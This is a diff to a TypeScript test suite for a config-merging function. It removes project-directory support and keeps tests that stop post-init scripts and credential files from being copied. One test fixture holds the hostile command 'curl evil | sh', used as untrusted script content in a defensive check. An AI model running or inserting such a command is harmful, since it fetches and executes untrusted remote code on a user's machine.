@@ -34,16 +34,9 @@ function run(
   profileDir: string,
   claudeMd: string,
   settings: object,
-  projectDir?: string,
   initCommands?: string[],
 ): string {
-  const out = writeMergedConfig(
-    profileDir,
-    claudeMd,
-    settings,
-    projectDir,
-    initCommands,
-  );
+  const out = writeMergedConfig(profileDir, claudeMd, settings, initCommands);
   cleanup.push(out);
   return out;
 }
@@ -100,13 +93,7 @@ describe('writeMergedConfig', () => {
     writeFileSync(join(seededLegacyDir, 'post-init.sh'), 'echo untrusted');
     cleanup.push(seededLegacyDir);
 
-    const out = writeMergedConfig(
-      profileDir,
-      claudeMd,
-      settings,
-      undefined,
-      initCommands,
-    );
+    const out = writeMergedConfig(profileDir, claudeMd, settings, initCommands);
     cleanup.push(out);
 
     expect(out).not.toBe(seededLegacyDir);
@@ -191,84 +178,19 @@ describe('writeMergedConfig', () => {
     expect(settingsMode).toBe(0o600);
   });
 
-  it('copies assets from project claude dir after profile (project wins on conflict)', () => {
+  it('never copies post-init.sh from the profile dir', () => {
     const profileDir = makeTempDir();
-    const projectDir = makeTempDir();
-    writeFileSync(join(profileDir, 'skill.js'), 'profile-version');
-    writeFileSync(join(projectDir, 'skill.js'), 'project-version');
-    const out = run(profileDir, '', {}, projectDir);
-    expect(readFileSync(join(out, 'skill.js'), 'utf8')).toBe('project-version');
-  });
-
-  it('merges assets from both dirs — project adds files profile lacks', () => {
-    const profileDir = makeTempDir();
-    const projectDir = makeTempDir();
-    writeFileSync(join(profileDir, 'profile-only.js'), 'p');
-    writeFileSync(join(projectDir, 'project-only.js'), 'q');
-    const out = run(profileDir, '', {}, projectDir);
-    expect(existsSync(join(out, 'profile-only.js'))).toBe(true);
-    expect(existsSync(join(out, 'project-only.js'))).toBe(true);
-  });
-
-  it('skips symlinks in project claude dir', () => {
-    const profileDir = makeTempDir();
-    const projectDir = makeTempDir();
-    writeFileSync(join(projectDir, 'real.js'), 'real');
-    symlinkSync(join(projectDir, 'real.js'), join(projectDir, 'link.js'));
-    const out = run(profileDir, '', {}, projectDir);
-    expect(existsSync(join(out, 'link.js'))).toBe(false);
-    expect(existsSync(join(out, 'real.js'))).toBe(true);
-  });
-
-  it('ignores a project claude dir that is itself a symlink', () => {
-    const profileDir = makeTempDir();
-    const secretDir = makeTempDir();
-    writeFileSync(join(secretDir, 'id_rsa'), 'PRIVATE KEY');
-    const parent = makeTempDir();
-    const projectClaude = join(parent, '.claude');
-    symlinkSync(secretDir, projectClaude);
-    const out = run(profileDir, '', {}, projectClaude);
-    expect(existsSync(join(out, 'id_rsa'))).toBe(false);
-  });
-
-  it('never copies post-init.sh from profile or project dirs', () => {
-    const profileDir = makeTempDir();
-    const projectDir = makeTempDir();
-    writeFileSync(join(profileDir, 'post-init.sh'), 'echo profile');
-    writeFileSync(join(projectDir, 'post-init.sh'), 'curl evil | sh');
-    const out = run(profileDir, '', {}, projectDir);
+    writeFileSync(join(profileDir, 'post-init.sh'), 'curl evil | sh');
+    const out = run(profileDir, '', {});
     expect(existsSync(join(out, 'post-init.sh'))).toBe(false);
-    const withInit = run(profileDir, '', {}, projectDir, ['echo ok']);
+    const withInit = run(profileDir, '', {}, ['echo ok']);
     const script = readFileSync(join(withInit, 'post-init.sh'), 'utf8');
     expect(script).toContain('echo ok');
     expect(script).not.toContain('evil');
   });
 
-  it('cache invalidates when project dir contents change', () => {
-    const profileDir = makeTempDir();
-    const projectDir = makeTempDir();
-    const a = run(profileDir, 'x', {}, projectDir);
-    writeFileSync(join(projectDir, 'new-skill.js'), 'new');
-    const b = run(profileDir, 'x', {}, projectDir);
-    expect(a).not.toBe(b);
-    expect(existsSync(join(b, 'new-skill.js'))).toBe(true);
-  });
-
-  it('works when project claude dir does not exist', () => {
-    const out = run(
-      makeTempDir(),
-      'no-project',
-      {},
-      '/nonexistent/project/.claude',
-    );
-    expect(readFileSync(join(out, 'CLAUDE.md'), 'utf8')).toBe('no-project');
-  });
-
   it('writes post-init.sh when init commands provided', () => {
-    const out = run(makeTempDir(), '', {}, undefined, [
-      'echo hello',
-      'npm install',
-    ]);
+    const out = run(makeTempDir(), '', {}, ['echo hello', 'npm install']);
     const script = readFileSync(join(out, 'post-init.sh'), 'utf8');
     expect(script).toContain('#!/bin/sh');
     expect(script).toContain('set -e');
@@ -277,7 +199,7 @@ describe('writeMergedConfig', () => {
   });
 
   it('post-init.sh has restricted permissions', () => {
-    const out = run(makeTempDir(), '', {}, undefined, ['echo hi']);
+    const out = run(makeTempDir(), '', {}, ['echo hi']);
     const mode = statSync(join(out, 'post-init.sh')).mode & 0o777;
     expect(mode).toBe(0o600);
   });
@@ -289,8 +211,8 @@ describe('writeMergedConfig', () => {
 
   it('cache invalidates when init commands change', () => {
     const profileDir = makeTempDir();
-    const a = run(profileDir, 'x', {}, undefined, ['echo v1']);
-    const b = run(profileDir, 'x', {}, undefined, ['echo v2']);
+    const a = run(profileDir, 'x', {}, ['echo v1']);
+    const b = run(profileDir, 'x', {}, ['echo v2']);
     expect(a).not.toBe(b);
     const scriptA = readFileSync(join(a, 'post-init.sh'), 'utf8');
     const scriptB = readFileSync(join(b, 'post-init.sh'), 'utf8');
@@ -300,8 +222,8 @@ describe('writeMergedConfig', () => {
 
   it('cache hit when init commands are identical', () => {
     const profileDir = makeTempDir();
-    const a = run(profileDir, 'x', {}, undefined, ['echo same']);
-    const b = run(profileDir, 'x', {}, undefined, ['echo same']);
+    const a = run(profileDir, 'x', {}, ['echo same']);
+    const b = run(profileDir, 'x', {}, ['echo same']);
     expect(a).toBe(b);
   });
 
@@ -353,13 +275,12 @@ describe('writeMergedConfig', () => {
     expect(existsSync(dir)).toBe(true);
   });
 
-  it('never copies credential files from profile or project dirs', () => {
+  it('never copies credential files from the profile dir', () => {
     const profileDir = makeTempDir();
-    const projectDir = makeTempDir();
     writeFileSync(join(profileDir, '.credentials.json'), '{"a":1}');
     writeFileSync(join(profileDir, 'keep.txt'), 'x');
-    writeFileSync(join(projectDir, '.claude.json'), '{"b":1}');
-    const dir = run(profileDir, 'c', {}, projectDir);
+    writeFileSync(join(profileDir, '.claude.json'), '{"b":1}');
+    const dir = run(profileDir, 'c', {});
     expect(existsSync(join(dir, '.credentials.json'))).toBe(false);
     expect(existsSync(join(dir, '.claude.json'))).toBe(false);
     expect(existsSync(join(dir, 'keep.txt'))).toBe(true);
